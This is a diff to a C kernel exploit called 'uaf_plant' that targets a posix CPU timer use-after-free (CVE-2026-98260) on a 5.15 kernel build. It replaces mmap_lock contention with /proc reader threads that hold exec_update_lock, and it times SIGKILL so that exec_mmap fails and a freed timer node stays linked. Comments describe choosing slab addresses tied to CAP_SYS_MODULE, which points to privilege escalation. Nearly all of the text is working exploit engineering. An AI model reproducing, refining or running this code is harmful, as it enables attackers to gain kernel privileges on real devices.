@@ -76,9 +76,9 @@
 #define NTIMERS 4096
 #define VICTIM_IDX 2048
 #define PREFILL_TIMERS 4096
-#define VMA_COUNT 50000
 #define HELPER_STACK (1 << 20)
-#define LOCKERS 4
+#define READER_THREADS 32
+#define READER_OK_MIN 8
 #define PAGE 4096UL
 #define SPRAY_MAX 32768
 #define MAX_SOCKS 1024
@@ -125,10 +125,10 @@ struct page_alloc_ev {
     int pid;
 };
 
-static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;
+static _Atomic int g_go, g_stop, g_reader_slot;
 static _Atomic int g_exec_tid, g_target_tgid, g_abort;
-static void *g_frag_base;
-static size_t g_frag_len;
+static int g_reader_fds[READER_THREADS];
+static unsigned g_reader_iters[READER_THREADS];
 static int g_ready_w = -1, g_ack_r = -1, g_tid_w = -1, g_pick_r = -1;
 /* PLANT_PTR defers arming until the parent picks a bit16=1 victim; other
  * plants keep the original fixed-index arm-at-create path. */
@@ -654,95 +654,130 @@ static void prefill_timers(int n)
     g_prefill_n = n;
 }
 
-static int prepare_fragmented_range(void)
+/*
+ * DZL2 trigger for CVE-2026-98260.
+ *
+ * On 6.12, exec_mmap() acquires mmap_lock via mmap_read_lock_killable(), so a
+ * SIGKILL arriving while locker threads hold mmap_lock aborts exec_mmap() with
+ * -EINTR and begin_new_exec() skips posix_cpu_timers_exit() before exit_itimers().
+ * On A176BXXS9DZL2 (5.15.197) disassembly of exec_mmap shows:
+ *   - down_write_killable(&sig->exec_update_lock) at exec_mmap+0x50, then
+ *   - uninterruptible down_read(&old_mm->mmap_lock) at exec_mmap+0x60 (state 2,
+ *     TASK_UNINTERRUPTIBLE in rwsem_down_read_slowpath), and only a core_state
+ *     check afterwards.
+ * Therefore mmap_lock mprotect contention cannot turn exec_mmap into -EINTR on
+ * DZL2: exec_mmap eventually succeeds, begin_new_exec runs posix_cpu_timers_exit
+ * and exit_itimers, and the zombie has an empty timerqueue (test3 silent miss).
+ *
+ * Instead, contend exec_mmap's killable exec_update_lock (signal + 0x400) from
+ * concurrent /proc readers: proc_pid_personality and proc_pid_syscall both take
+ * down_read_killable(&task->signal->exec_update_lock) and hold it across
+ * ptrace_may_access() and seq_printf(). Independent open fds per reader give
+ * independent seq_file locks, so readers overlap on multiple CPUs and keep
+ * exec_update_lock read-locked. rwsem_write_trylock only succeeds on count==0,
+ * and rwsem_try_write_lock sets HANDOFF and fails while readers are active,
+ * after which the slowpath checks signal_pending_state (TASK_KILLABLE 0x102)
+ * for a pending SIGKILL (pending.signal byte 1 bit 0) and returns -EINTR.
+ *
+ * killer_fn spins on tgkill(tgid, old_etid, 0). That returns ESRCH only after
+ * de_thread's exchange_tids and release_task(L)->detach_pid() have unlinked
+ * the original etid struct pid from L. Sending SIGKILL right after ESRCH keeps
+ * it pending while Y finishes release_task(L), unshare_files, set_mm_exe_file
+ * and inode_permission (none of which checks signals before exec_mmap), so
+ * exec_mmap fails with -EINTR and begin_new_exec skips both
+ * posix_cpu_timers_exit() and exit_itimers(). point_of_no_return is already set
+ * (begin_new_exec+0xd0), and bprm_execve skips force_fatal_sig(SIGSEGV) because
+ * SIGKILL is already pending, so get_signal() exits Y via SIGKILL do_exit():
+ * exit_itimers() frees k_itimer via RCU while the stale node stays linked in
+ * Y->posix_cputimers until parent waitpid() reaps Y.
+ */
+static int reader_fn(void *x)
 {
-    size_t len = (size_t)VMA_COUNT * PAGE;
-    int fd = (int)syscall(SYS_memfd_create, "vma-page", 1);
-    void *base;
-    if (fd < 0 || ftruncate(fd, PAGE)) return -1;
-    base = mmap(NULL, len, PROT_NONE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (base == MAP_FAILED) return -1;
-    for (unsigned long i = 0; i < VMA_COUNT; i++) {
-        void *want = (char *)base + i * PAGE;
-        if (mmap(want, PAGE, PROT_READ, MAP_SHARED | MAP_FIXED, fd, 0) != want)
-            return -1;
+    unsigned slot = (unsigned)atomic_fetch_add(&g_reader_slot, 1);
+    char buf[128];
+    unsigned long long spin = 0;
+    unsigned good = 0;
+
+    (void)x;
+    pin((int)(slot % 8U));
+    if (slot >= READER_THREADS || g_reader_fds[slot] < 0)
+        _exit(0);
+    while (!atomic_load(&g_stop) && !atomic_load(&g_abort) &&
+           spin < 4000000ULL) {
+        ssize_t r = pread(g_reader_fds[slot], buf, sizeof(buf), 0);
+        /* A positive byte count proves show() ran past down_read_killable
+         * and ptrace_may_access and formatted seq_printf into the buffer. */
+        if (r > 0)
+            good++;
+        if ((++spin & 15ULL) == 0)
+            g_reader_iters[slot] = good;
     }
-    close(fd);
-    g_frag_base = base; g_frag_len = len;
+    g_reader_iters[slot] = good;
+    _exit(0);
     return 0;
 }
 
-static int locker_fn(void *x)
+static int zombie_seen_proc(int tgid)
 {
-    static const int locker_cpus[LOCKERS] = { 1, 3, 4, 5 };
-    int prot = PROT_NONE;
-    unsigned slot = (unsigned)atomic_fetch_add(&g_locker_cpu, 1);
-    (void)x;
-    pin(locker_cpus[slot % LOCKERS]);
-    while (!atomic_load(&g_go) && !atomic_load(&g_abort)) sched_yield();
-    if (atomic_load(&g_abort))
-        _exit(0);
-    atomic_fetch_add(&g_locker_started, 1);
-    while (!atomic_load(&g_stop) && !atomic_load(&g_abort)) {
-        syscall(SYS_mprotect, g_frag_base, g_frag_len, prot);
-        prot = prot == PROT_NONE ? PROT_READ : PROT_NONE;
-    }
-    _exit(0);
+    char path[48], buf[256];
+    int fd;
+    ssize_t n;
+
+    snprintf(path, sizeof(path), "/proc/%d/stat", tgid);
+    fd = open(path, O_RDONLY);
+    if (fd < 0)
+        return 1; /* gone (ESRCH/ENOENT) */
+    n = read(fd, buf, sizeof(buf) - 1);
+    close(fd);
+    if (n <= 0)
+        return 0;
+    buf[n] = 0;
+    char *p = strrchr(buf, ')');
+    return p && p[1] == ' ' && (p[2] == 'Z' || p[2] == 'X');
 }
+
 static int killer_fn(void *x)
 {
-    int tid, tgid;
+    int tid = 0, tgid;
+    unsigned long long spin = 0;
+
     (void)x;
     pin(2);
-    while (!(tid = atomic_load(&g_exec_tid)) && !atomic_load(&g_abort))
+    while (!(tid = atomic_load(&g_exec_tid)) && !atomic_load(&g_abort) &&
+           spin++ < 200000000ULL)
         sched_yield();
-    if (atomic_load(&g_abort))
+    if (!tid || atomic_load(&g_abort)) {
+        atomic_store(&g_stop, 1);
         _exit(0);
+    }
     tgid = atomic_load(&g_target_tgid);
+    spin = 0;
     for (;;) {
         long r = syscall(SYS_tgkill, tgid, tid, 0);
-        if (r < 0 && errno == ESRCH) break;
-        sched_yield();
-    }
-    syscall(SYS_tgkill, tgid, tgid, SIGKILL);
-    /*
-     * Keep the mmap_lock contention alive until the dying task is gone.
-     * The SIGKILL only turns the contended read lock into -EINTR; if the
-     * lockers stop as soon as it is sent, the exec can take the fast path
-     * through exec_mmap, run posix_cpu_timers_exit() and leave no stale
-     * node for the reap (a silent plant miss).
-     */
-    for (int i = 0; i < 2000; i++) {
-        char path[48], buf[256];
-        long r;
-
-        snprintf(path, sizeof(path), "/proc/%d/stat", tgid);
-        r = -1;
-        {
-            int fd = open(path, O_RDONLY);
-
-            if (fd >= 0) {
-                ssize_t n = read(fd, buf, sizeof(buf) - 1);
-
-                close(fd);
-                if (n > 0) {
-                    char *p;
-
-                    buf[n] = 0;
-                    p = strrchr(buf, ')');
-                    if (p && p[1] == ' ' && p[2] == 'Z')
-                        break;
-                }
-            }
-        }
-        r = syscall(SYS_tgkill, tgid, tgid, 0);
         if (r < 0 && errno == ESRCH)
             break;
-        usleep(200);
+        if ((++spin & 0x3ffffULL) == 0 && atomic_load(&g_abort))
+            break;
+        sched_yield();
+    }
+    if (!atomic_load(&g_abort)) {
+        /* First SIGKILL immediately, then keep re-sending for up to ~40 ms so
+         * both the pre-sleep signal check and any TASK_KILLABLE schedule wake
+         * in rwsem_down_write_slowpath see SIGKILL. Stop once Y is a zombie
+         * (do_exit has already run exit_itimers by then). */
+        for (int i = 0; i < 200; i++) {
+            syscall(SYS_tgkill, tgid, tgid, SIGKILL);
+            if (i >= 8 && (i & 3) == 0 && zombie_seen_proc(tgid))
+                break;
+            usleep(200);
+        }
+        syscall(SYS_tgkill, tgid, tgid, SIGKILL);
     }
     atomic_store(&g_stop, 1);
     _exit(0);
+    return 0;
 }
+
 static int spawn_vm_helper(int (*fn)(void *))
 {
     void *st = mmap(NULL, HELPER_STACK, PROT_READ | PROT_WRITE,
@@ -768,9 +803,12 @@ static void *exec_thread(void *x)
         (char *)"uaf_plant", (char *)"--exec-ok", NULL
     };
     char *const envp[] = { NULL };
+    int tid;
     (void)x;
     pin(2);
     prctl(PR_SET_NAME, "yexec", 0, 0, 0);
+    tid = (int)syscall(SYS_gettid);
+    atomic_store(&g_exec_tid, tid);
     memset(&ev_none, 0, sizeof(ev_none));
     ev_none.sigev_notify = SIGEV_NONE;
     memset(&ev_victim, 0, sizeof(ev_victim));
@@ -799,7 +837,6 @@ static void *exec_thread(void *x)
                 target_abort(121);
         }
     }
-    int tid = (int)syscall(SYS_gettid);
     if (write(g_tid_w, &tid, sizeof(tid)) != sizeof(tid)) target_abort(122);
     {
         int pick = 0;
@@ -807,7 +844,7 @@ static void *exec_thread(void *x)
         /*
          * The parent validates all timer allocations and, for PLANT_PTR,
          * selects a fully owned slab whose stale node address carries
-         * CAP_SYS_MODULE.  A bad or missing selection exits here, before
+         * CAP_SYS_MODULE. A bad or missing selection exits here, before
          * exec, so no stale timer or zombie is created.
          */
         alarm(30);
@@ -829,11 +866,7 @@ static void *exec_thread(void *x)
             target_abort(121);
         }
     }
-    atomic_store(&g_exec_tid, tid);
     atomic_store(&g_go, 1);
-    while (atomic_load(&g_locker_started) < LOCKERS) sched_yield();
-    for (volatile unsigned long i = 0; i < 5000000UL; i++)
-        __asm__ volatile("" ::: "memory");
     execve("/proc/self/exe", argv, envp);
     _exit(123);
 }
@@ -842,15 +875,54 @@ static void run_target(void)
 {
     pthread_t th;
     sigset_t set;
+    char path[128], alt[128];
+    int ok_fds = 0, nspawn = 0;
+    unsigned long long good_sum = 0;
+
     atomic_store(&g_target_tgid, (int)getpid());
+    atomic_store(&g_stop, 0);
+    atomic_store(&g_abort, 0);
+    atomic_store(&g_reader_slot, 0);
     pin(2);
-    if (prepare_fragmented_range()) _exit(110);
-    for (int i = 0; i < LOCKERS; i++)
-        if (spawn_vm_helper(locker_fn) < 0) _exit(111);
-    if (spawn_vm_helper(killer_fn) < 0) _exit(112);
+    prctl(PR_SET_DUMPABLE, 1, 0, 0, 0);
+    snprintf(path, sizeof(path), "/proc/%d/personality", (int)getpid());
+    snprintf(alt, sizeof(alt), "/proc/%d/syscall", (int)getpid());
+
+    for (int i = 0; i < READER_THREADS; i++) {
+        const char *p1 = (i & 1) ? alt : path;
+        const char *p2 = (i & 1) ? path : alt;
+        int fd = open(p1, O_RDONLY);
+        if (fd < 0)
+            fd = open(p2, O_RDONLY);
+        if (fd >= 0)
+            g_reader_fds[ok_fds++] = fd;
+    }
+
+    for (int i = 0; i < ok_fds; i++) {
+        if (spawn_vm_helper(reader_fn) < 0)
+            break;
+        nspawn++;
+    }
+
+    /* Warmup gate before any timer or exec setup: require enough independent
+     * fds/readers and confirmed positive-byte seq reads (proof that readers
+     * enter proc_pid_* show() and hold exec_update_lock for read). Failure
+     * aborts child cleanly before timers exist, with no held zombie. */
+    usleep(30000);
+    for (int i = 0; i < nspawn; i++)
+        good_sum += g_reader_iters[i];
+    if (ok_fds < READER_OK_MIN || nspawn < READER_OK_MIN || good_sum < 200) {
+        atomic_store(&g_abort, 1);
+        _exit(116);
+    }
+
+    if (spawn_vm_helper(killer_fn) < 0)
+        _exit(117);
+
     sigemptyset(&set); sigaddset(&set, SIGRTMIN);
     pthread_sigmask(SIG_BLOCK, &set, NULL);
-    if (pthread_create(&th, NULL, exec_thread, NULL)) _exit(114);
+    if (pthread_create(&th, NULL, exec_thread, NULL))
+        _exit(114);
     for (;;) sched_yield();
 }
 
@@ -1548,9 +1620,11 @@ static void run_plant(unsigned long long target, int kind, int tag,
     close(ready_p[1]); close(ack_p[0]); close(tid_p[1]); close(pick_p[0]);
     char ch;
     if (read(ready_p[0], &ch, 1) != 1) {
-        logf("[-] plant%d trigger never ready\n", tag);
-        kill(T, SIGKILL);
-        waitpid(T, NULL, 0);
+        int st = 0;
+        int pr = waitpid(T, &st, 0);
+
+        logf("[-] plant%d trigger never ready (child_status=%d, waitpid=%d); aborted before timers\n",
+             tag, WIFEXITED(st) ? WEXITSTATUS(st) : -1, pr);
         return;
     }
     trace_start();
